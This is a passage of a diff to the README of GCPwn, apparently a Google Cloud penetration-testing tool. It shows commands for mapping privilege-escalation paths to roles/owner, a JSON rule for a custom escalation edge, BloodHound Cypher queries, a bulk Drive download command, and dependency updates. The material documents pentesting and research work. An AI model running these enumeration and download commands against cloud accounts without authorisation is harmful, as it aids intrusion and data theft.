-modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --no-direct
-
-# enumerate every path (not just the shortest per principal), summarized per target
-modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --all-paths --summary
-
-# exclude any path passing through a node/principal (e.g. a break-glass SA)
-modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --exclude-node break-glass-sa
-
-# skip Google-managed service agents as path sources (cuts expected-by-design noise)
-modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --exclude-service-agents
+modules run process_og_node_color_images \
+  --push-custom-node-attributes-url http://127.0.0.1:8080/api/v2/custom-nodes \
+  --custom-node-auth-mode signature \
+  --push-custom-node-attributes-token-id <TOKEN_ID> \
+  --push-custom-node-attributes-token-key <TOKEN_KEY>
 ```
 
-`--all-paths` enumerates **every** distinct route each principal has to a target. By default only the single shortest path per principal is shown, so a principal that can reach the target several different ways appears once (via its shortest route) and the other routes are hidden.
+### Adding Your Own Edges TLDR
 
-`--at-scope` accepts the project/folder/org **id or number**, with or without the `projects/`/`folders/`/`organizations/` prefix (not the display name). When the target is a basic role (`roles/owner`/`editor`/`viewer`), the query also auto-includes bindings that can set that scope's IAM, since holding them is equivalent to granting yourself the role.
+To add a custom privilege-escalation edge, edit `og_defined_edges.json`. We cover a single-permission edge below; multi-permission rules are covered in the wiki.
 
-`--exact-scope` (only with `--at-scope`): match **only** targets whose own scope is exactly the one you named — not grants inherited **down** into its descendants. Without it, `--at-scope` is broader and also matches grants that apply inside the scope by inheritance. For example, `--to-role roles/owner --at-scope organizations/123456789 --exact-scope` finds owner **on the organization itself**, whereas dropping `--exact-scope` also includes owner inherited down into the org's folders and projects.
+1. Add the permission to the role dictionary. If `cloudkms.cryptoKeys.update` isn't already in `gcpwn/mappings/og_permission_to_roles_map.json`, add it to `scripts/build_predfined_perm_to_role_input.txt` and run `./scripts/build_predefined_perm_to_roles.sh scripts/build_predfined_perm_to_role_input.txt > perm_to_role_mappings.json`, then replace `og_permission_to_roles_map.json`. Or add the mapping manually using https://docs.cloud.google.com/iam/docs/roles-permissions.
+
+2. Add a rule to `og_defined_edges.json`. `resource_scopes_possible` is where you might see a binding with that permission; `resource_types` are the actual target nodes. When the permission is bound at the project level, gcpwn fans out to matching resource nodes rather than stopping at the project.
+
+```json
+"single_permission_rules": {
+  "CAN_DISABLE_KMS_KEY": {
+    "permission": "cloudkms.cryptoKeys.update",
+    "description": "Can update KMS crypto key settings including disabling or changing key behavior.",
+    "resource_scopes_possible": ["project", "kmscryptokey"],
+    "target_selector": {
+      "mode": "resource_types",
+      "resource_types": ["kmscryptokey"]
+    }
+  }
+}
+```
+
+3. The resulting edge in BloodHound:
+
+```text
+user:alice@example.com
+  -[HAS_IAM_BINDING]->
+iambinding:roles/cloudkms.admin@project:my-project
+  -[CAN_DISABLE_KMS_KEY]->
+resource:projects/my-project/locations/us-central1/keyRings/prod/cryptoKeys/app-key
+```
+
+### OpenGraph Cypher TLDR
+
+A few useful queries for exploring the graph in the BloodHound UI. Remove/alter the `LIMIT` clause as needed.
+
+```cypher
+-- See everything
+MATCH (n)-[r]->(m) RETURN n, r, m LIMIT 1000
+
+-- Hide service-agent noise
+MATCH (n)-[r]->(m)
+WHERE coalesce(n.is_service_agent, false) = false
+  AND coalesce(m.is_service_agent, false) = false
+RETURN n, r, m LIMIT 1000
+
+-- Who holds roles/owner (or any role — swap the value)
+MATCH p=(principal)-[:HAS_IAM_BINDING]->(binding:GCPIamSimpleBinding)
+WHERE binding.role_name IN ["roles/owner"]
+OPTIONAL MATCH (binding)-[r]->(target)
+RETURN principal, binding, r, target, p LIMIT 1000
+
+-- Service account → service account paths (up to 6 hops)
+MATCH p=(sa1:GCPServiceAccount)-[*1..6]->(sa2)
+WHERE (sa2:GCPServiceAccount OR sa2:GCPServiceAccountResource) AND sa1 <> sa2
+RETURN p LIMIT 500
+```
 
 ## Module/Data Output TLDR
 
@@ -805,39 +495,29 @@ GCPwn records what it does in a few places, so you can (a) reconstruct your own 
 modules run enum_drive --all-users --download --throttle 2 | grep '^\[DOWNLOAD\]'
 ```
 
-## Scripts Folder TLDR
-
-Scripts under `scripts/` are included in this GitHub repository to support setup, customization, and development workflows.
-
-They are not required for normal tool usage and are not part of the standard runtime path for the installed package.
-
-Use them when you want to modify behavior, regenerate mapping data, or follow advanced project workflows.
-
-For context, review the wiki and the OpenGraph instructions for adding an edge in this README.
-
 ## Dependency Inventory
 
 Direct runtime dependencies are sourced from `requirements.txt` (and loaded via `pyproject.toml`).
 
 ### Core utilities
 
-- `boto3>=1.43.45,<2` (includes `botocore` transitively)
-- `pandas==3.0.3`
+- `boto3>=1.44.20,<2` (includes `botocore` transitively)
+- `pandas==3.1.2`
 - `requests==2.34.2`
 
 ### Google API and auth libraries
 
-- `google-api-core==2.31.0`
-- `google-api-python-client==2.198.0`
-- `google-auth-httplib2==0.4.0`
+- `google-api-core==2.46.0`
+- `google-api-python-client==2.204.0`
+- `google-auth-httplib2==0.4.4`
 
 ### Google Cloud client libraries
 
-- The 44 `google-cloud-*` service client libraries (roughly one per enumerated service) are pinned in `requirements.txt` — e.g. `google-cloud-compute`, `google-cloud-storage`, `google-cloud-resource-manager`, `google-cloud-bigquery`, `google-cloud-secret-manager`, `google-cloud-iam`, `google-cloud-container`, etc.
+- 60+ `google-cloud-*` service client libraries (roughly one per enumerated service) are pinned in `requirements.txt` — e.g. `google-cloud-compute`, `google-cloud-storage`, `google-cloud-resource-manager`, `google-cloud-bigquery`, `google-cloud-secret-manager`, `google-cloud-iam`, `google-cloud-container`, etc.
 
 ### Vertex/GenAI support
 
-- `google-genai==2.11.0`
+- `google-genai==3.8.0`
 
 ### Optional extras
 
@@ -870,31 +550,15 @@ Tip: If you want an SBOM from GitHub, open this repository and go to `Insights` 
 - `tests/`: unit and module-contract tests.
 - `databases/`: a single SQLite database (`gcpwn.db`) holding workspaces, sessions, and service data (workspace deletes cascade to all of a workspace's rows).
 
-## Who Is This For?
+## About
 
-- **Pentesters:** automate large portions of GCP recon and exploit-path discovery.
-- **Cloud security learners:** quickly map APIs/resources and permission behavior.
-- **Security researchers:** batch module execution + centralized data/action collection for deeper analysis/proxying.
+**Who is this for?** Pentesters automating GCP recon and exploit-path discovery; cloud security learners mapping APIs and permissions; security researchers doing batch enumeration and analysis.
 
-## Author, Contributors, and License
+**Author:** Scott (@WebbinRoot) via NetSPI · **License:** BSD-3-Clause · PRs and issues welcome.
 
-- Author: Scott (@WebbinRoot) via NetSPI
-- License: BSD-3-Clause (`LICENSE`)
-- Contributors: PRs and issues welcome
-
-## Resources
-
-Tool has changed in several ways and new videos are coming. For now, the following should provide a good resource:
-
+**Talks and writeups:**
 - fwd:cloudsec 2024: https://www.youtube.com/watch?v=opvv9h3Qe0s
 - DEF CON 32 Cloud Village: https://www.youtube.com/watch?v=rxXyYo1n9cw
 - Introduction blog: https://www.netspi.com/blog/technical-blog/cloud-pentesting/introduction-to-gcpwn-part-1/
 
-## Credits
-
-Built on the shoulders of giants; inspiration, code, and/or supporting research included from:
-
-- GMap API Scanner: https://github.com/ozguralp/gmapsapiscanner
-- Rhino Security: https://rhinosecuritylabs.com/gcp/privilege-escalation-google-cloud-platform-part-1/
-- GCPBucketBrute: https://github.com/RhinoSecurityLabs/GCPBucketBrute
-- Google Cloud Python docs: https://cloud.google.com/python/docs/reference
+**Credits:** Built on the shoulders of giants — [GMap API Scanner](https://github.com/ozguralp/gmapsapiscanner), [Rhino Security privilege escalation research](https://rhinosecuritylabs.com/gcp/privilege-escalation-google-cloud-platform-part-1/), [GCPBucketBrute](https://github.com/RhinoSecurityLabs/GCPBucketBrute), [Google Cloud Python docs](https://cloud.google.com/python/docs/reference).
